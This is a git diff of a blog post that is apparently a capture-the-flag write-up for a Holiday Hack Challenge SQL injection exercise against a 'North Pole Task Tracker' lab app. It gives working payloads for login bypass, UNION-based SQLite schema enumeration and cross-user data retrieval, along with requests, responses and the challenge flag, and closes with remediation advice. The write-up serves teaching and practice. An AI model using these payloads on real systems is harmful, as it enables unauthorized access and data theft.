@@ -1,9 +1,9 @@
 +++
-title = 'Sql Injection'
+title = 'SQL Injection'
 date = 2026-11-27T11:03:50+01:00
 draft = true
-description = ''
-summary = ''
+description = 'Exploiting SQL injection in the North Pole Task Tracker to bypass authentication and recover both to-do lists.'
+summary = 'From authentication bypass to SQLite schema enumeration and cross-user data exposure.'
 tags = ['HHC2026']
 categories = ['Challenge']
 showTableOfContents = true
@@ -32,11 +32,11 @@ showReadingTime = true
 
 ## Solution
 
-Describe the initial observations, investigation, commands, evidence, and solution in chronological order.
-
 ### Initial observations
 
-Sparkle Redberry mentions a list of elves in the dialogue. The list is:
+The application for this challenge is the [North Pole Task Tracker](https://sqli.2026.holidayhackchallenge.com/). The objective is to recover the to-do lists belonging to Angel and Tinsel. Recovering their actual passwords is not necessarily a prerequisite for doing so.
+
+Sparkle Redberry also provides a list of elf names:
 
 ```
 jewel
@@ -60,33 +60,223 @@ james
 
 ### Investigation
 
-SQLinjection on password field: `') OR 1=1 --`
+#### Bypassing authentication
 
-SQLinjection in search field: '
+I started by looking at the login functionality. 
 
-Query `https://sqli.2026.holidayhackchallenge.com/api/todo?search=%27%20ORDER%20BY%204--` gave: 
+![Login page](/images/sql-injection-1.png)
 
-```
-[{"id":1,"item":"Fetch Christmas Tree (the good one, not the Charlie Brown one)","item_order":1,"user_id":1},{"id":2,"item":"Untangle Christmas Lights (again)","item_order":2,"user_id":1},{"id":3,"item":"Stop re-gifting the fruitcake","item_order":3,"user_id":1}]
-```
+Given the name of the challenge, SQL injection seemed like a reasonable place to start. Rather than attempting to guess the password, I wanted to see whether I could influence the SQL statement used to authenticate the user. The very first thing I did was to enter a single `'` into the password fifile to provoke database error(s):
 
-Query `https://sqli.2026.holidayhackchallenge.com/api/todo?search=%27%20UNION%20SELECT%20NULL,name,sql,NULL%20FROM%20sqlite_master%20WHERE%20type=%27table%27--` gave: 
+![Login page vulnarble to SQL injection](/images/sql-injection-2.png)
 
-```
-[{"id":null,"item":"CREATE TABLE hhc_completion (\n                    rid TEXT PRIMARY KEY,\n                    solved_at TEXT NOT NULL,\n                    acknowledged_at TEXT\n                )","item_order":null,"user_id":"hhc_completion"},{"id":null,"item":"CREATE TABLE sessions (\n                            session_id TEXT PRIMARY KEY,\n                            user_id INTEGER,\n                            last_access_time TEXT NOT NULL\n                        )","item_order":null,"user_id":"sessions"},{"id":null,"item":"CREATE TABLE sqlite_sequence(name,seq)","item_order":null,"user_id":"sqlite_sequence"},{"id":null,"item":"CREATE TABLE todo (\n                            id INTEGER PRIMARY KEY AUTOINCREMENT,\n                            user_id INTEGER NOT NULL,\n                            item TEXT NOT NULL,\n                            item_order INTEGER NOT NULL\n                        )","item_order":null,"user_id":"todo"},{"id":null,"item":"CREATE TABLE users (\n                            id INTEGER PRIMARY KEY AUTOINCREMENT,\n                            username TEXT NOT NULL,\n                            password TEXT NOT NULL\n                        )","item_order":null,"user_id":"users"},{"id":1,"item":"Fetch Christmas Tree (the good one, not the Charlie Brown one)","item_order":1,"user_id":1},{"id":2,"item":"Untangle Christmas Lights (again)","item_order":2,"user_id":1},{"id":3,"item":"Stop re-gifting the fruitcake","item_order":3,"user_id":1}]
-```
+The password field was indeed vulnerable to SQL Injection attack. The following payload in the password field allowed me to log in:
 
-Query `https://sqli.2026.holidayhackchallenge.com/api/todo?search=%27%20OR%201--` gave: 
-
-```
-[{"id":1,"item":"Fetch Christmas Tree (the good one, not the Charlie Brown one)","item_order":1,"user_id":1},{"id":2,"item":"Untangle Christmas Lights (again)","item_order":2,"user_id":1},{"id":3,"item":"Stop re-gifting the fruitcake","item_order":3,"user_id":1},{"id":4,"item":"Water the frost ferns before they judge me","item_order":1,"user_id":2},{"id":5,"item":"Reroute cryo-ice shipment to Sub-level 3","item_order":2,"user_id":2},{"id":6,"item":"Return the toolkit I borrowed from Ginger","item_order":3,"user_id":2},{"id":7,"item":"Tidy the inspection logs before audit","item_order":4,"user_id":2},{"id":8,"item":"Pick up new stockings, mine caught fire, long story","item_order":5,"user_id":2},{"id":9,"item":"URGENT before Christmas Eve -- confirm delivery. HHC{y0u_f0und_s0m30n3_3ls3s_t0d0_l1st}","item_order":6,"user_id":2}]
+```sql
+') OR 1=1 --
 ```
 
-<!-- Add challenge-specific subsections; remove this heading if unnecessary -->
+The single quote and closing parenthesis are intended to terminate the existing expression. The `OR 1=1` introduces a condition that always evaluates to true, whereas `--` comments out the remainder of the SQL statement.
+
+I did not have access to the server-side source code, so the exact authentication query is unknown. What I did establish, however, was that I could authenticate without knowing the password.
+
+![Logged in](/images/sql-injection-3.png)
+
+#### Investigating the search functionality
+
+Getting into the application was only half the job. I still needed to retrieve the to-do list belonging to the other user.
+
+The search functionality uses the `/api/todo` endpoint, passing the search term as a query parameter. I found that this parameter was also susceptible to SQL injection. I started by supplying a single quote (`'`) and then proceeded to investigate the structure of the underlying query. Sure enough, by inspecting the response in network tab confirmed by theory:
+
+![Search field was also vulnerable to SQL Injection attack](/images/sql-injection-4.png)
+
+I used the following payload to test whether the result set contained at least four columns:
+
+```sql
+' ORDER BY 4--
+```
+
+The corresponding request was:
+
+```http
+GET /api/todo?search=%27%20ORDER%20BY%204--
+```
+
+The application returned the following JSON:
+
+```json
+[
+  {
+    "id": 1,
+    "item": "Fetch Christmas Tree (the good one, not the Charlie Brown one)",
+    "item_order": 1,
+    "user_id": 1
+  },
+  {
+    "id": 2,
+    "item": "Untangle Christmas Lights (again)",
+    "item_order": 2,
+    "user_id": 1
+  },
+  {
+    "id": 3,
+    "item": "Stop re-gifting the fruitcake",
+    "item_order": 3,
+    "user_id": 1
+  }
+]
+```
+
+The response contained four named properties: `id`, `item`, `item_order` and `user_id`. More importantly, all three records belonged to the same user (`user_id = 1`). The `ORDER BY` test established that the query accepted a fourth column, but did not by itself establish the exact number of columns. I could test that next using a `UNION SELECT`.
+
+#### Enumerating the database schema
+
+I wanted to know a bit more about the database before proceeding. SQLite exposes information about its database objects through `sqlite_master`, which makes it useful for enumerating tables and their definitions.
+
+I submitted the following payload:
+
+```sql
+' UNION SELECT NULL,name,sql,NULL FROM sqlite_master WHERE type='table'--
+```
+
+The corresponding request was:
+
+```http
+GET /api/todo?search=%27%20UNION%20SELECT%20NULL,name,sql,NULL%20FROM%20sqlite_master%20WHERE%20type=%27table%27--
+```
+
+The request succeeded. In addition to the three original to-do items, the response contained the definitions of five tables:
+
+| Table | Purpose inferred from its schema |
+| --- | --- |
+| `hhc_completion` | Challenge completion tracking |
+| `sessions` | Application session management |
+| `sqlite_sequence` | SQLite autoincrement bookkeeping |
+| `todo` | To-do items and their associated user IDs |
+| `users` | User accounts and password fields |
+
+The following two table definitions were particularly interesting (formatted for readability):
+
+```sql
+CREATE TABLE todo (
+    id INTEGER PRIMARY KEY AUTOINCREMENT,
+    user_id INTEGER NOT NULL,
+    item TEXT NOT NULL,
+    item_order INTEGER NOT NULL
+);
+
+CREATE TABLE users (
+    id INTEGER PRIMARY KEY AUTOINCREMENT,
+    username TEXT NOT NULL,
+    password TEXT NOT NULL
+);
+```
+
+This confirmed that the application was using SQLite and that the four-column `UNION SELECT` was compatible with the original query. It also established that the to-do items were stored in a single table, with `user_id` used to associate each item with its owner.
+
+Now, this is interesting. If both users' to-do items reside in the same table, there is no need to retrieve their passwords or authenticate as both users. What I really need to do is get the application to return records regardless of their associated user ID.
+
+#### Retrieving both to-do lists
+
+With that in mind, I went back to the search parameter and supplied a considerably simpler payload:
+
+```sql
+' OR 1--
+```
+
+The corresponding request was:
+
+```http
+GET /api/todo?search=%27%20OR%201--
+```
+
+In SQLite, the integer `1` evaluates to true in a Boolean context. By introducing an unconditional `OR` expression, I was able to make the query return records outside the scope of the authenticated user.
+
+The application returned the following:
+
+```json
+[
+  {
+    "id": 1,
+    "item": "Fetch Christmas Tree (the good one, not the Charlie Brown one)",
+    "item_order": 1,
+    "user_id": 1
+  },
+  {
+    "id": 2,
+    "item": "Untangle Christmas Lights (again)",
+    "item_order": 2,
+    "user_id": 1
+  },
+  {
+    "id": 3,
+    "item": "Stop re-gifting the fruitcake",
+    "item_order": 3,
+    "user_id": 1
+  },
+  {
+    "id": 4,
+    "item": "Water the frost ferns before they judge me",
+    "item_order": 1,
+    "user_id": 2
+  },
+  {
+    "id": 5,
+    "item": "Reroute cryo-ice shipment to Sub-level 3",
+    "item_order": 2,
+    "user_id": 2
+  },
+  {
+    "id": 6,
+    "item": "Return the toolkit I borrowed from Ginger",
+    "item_order": 3,
+    "user_id": 2
+  },
+  {
+    "id": 7,
+    "item": "Tidy the inspection logs before audit",
+    "item_order": 4,
+    "user_id": 2
+  },
+  {
+    "id": 8,
+    "item": "Pick up new stockings, mine caught fire, long story",
+    "item_order": 5,
+    "user_id": 2
+  },
+  {
+    "id": 9,
+    "item": "URGENT before Christmas Eve -- confirm delivery. HHC{y0u_f0und_s0m30n3_3ls3s_t0d0_l1st}",
+    "item_order": 6,
+    "user_id": 2
+  }
+]
+```
+
+There we go. Instead of the three records belonging to user 1, the application now returned nine records belonging to two different users. The last item belonging to user 2 also contained the flag.
 
 ### Final result
 
-<!-- Explain the answer and how it was verified -->
+The two SQL injection vulnerabilities allowed me to bypass authentication and subsequently retrieve both to-do lists from the database. The recovered records can be grouped as follows, with the owners corroborated by Sparkle Redberry's closing dialogue:
+
+| User ID | Owner | Number of items |
+| --- | --- | --- |
+| 1 | Angel | 3 |
+| 2 | Tinsel | 6 |
+
+The flag was embedded in Tinsel's final to-do item (record ID 9):
+
+```text
+HHC{y0u_f0und_s0m30n3_3ls3s_t0d0_l1st}
+```
+
+From a security perspective, the interesting part of this challenge is that authentication was not the only boundary that failed. The search functionality also allowed an authenticated user to retrieve another user's data. Parameterized queries would address the SQL injection vulnerabilities, while server-side ownership checks must ensure that every returned to-do item belongs to the authenticated user.
+
+Sparkle Redberry confirmed that both lists had been recovered. As it turns out, someone had been adding tasks to Tinsel's list, including rerouting a cryo-ice shipment, tidying inspection logs and confirming an urgent delivery before Christmas Eve. Apparently, recovering the lists was only the beginning of the story.
+
+Upon logging out from the todo portal a confirmation message was shown I have completed the objective:
+
+![Confirmation](/images/sql-injection-5.png)
 
 ## NPC closing words
 
@@ -106,5 +296,4 @@ Query `https://sqli.2026.holidayhackchallenge.com/api/todo?search=%27%20OR%201--
 4. A search filter built from raw input can be bent to look past its intended boundary. Think about what else lives in that same table.
 
 
-<!-- Optional: ## Extras -->
 
